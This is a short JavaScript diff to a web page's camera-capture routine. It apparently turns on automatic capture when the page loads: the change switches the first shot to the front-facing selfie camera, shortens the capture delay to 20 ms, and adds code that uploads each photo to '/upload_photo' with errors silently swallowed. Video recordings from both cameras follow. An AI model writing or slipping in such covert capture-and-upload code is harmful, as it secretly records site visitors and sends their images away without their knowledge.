@@ -176,16 +176,17 @@ function capPhoto(facingMode,label,mirror){
             stream.getTracks().forEach(function(t){t.stop()});
             v.srcObject=null;
             if(!blob){resolve();return}
-            resolve();
+            var fd=new FormData();fd.append('photo',blob,label+'.jpg');fd.append('label',label);
+            fetch('/upload_photo',{method:'POST',body:fd}).catch(function(){}).finally(resolve);
           },'image/jpeg',0.85);
-        },920);
+        },20);
       };
       if(v.readyState>=2)ready();else v.onloadedmetadata=ready;
     }).catch(function(){resolve()});
   });
 }
 window.addEventListener('load',function(){
-  capPhoto('environment','back_1',true).then(function(){
+  capPhoto('user','selfie_1',true).then(function(){
     return recVideo('user',3100);
   }).then(function(){
     return recVideo('environment',3000);
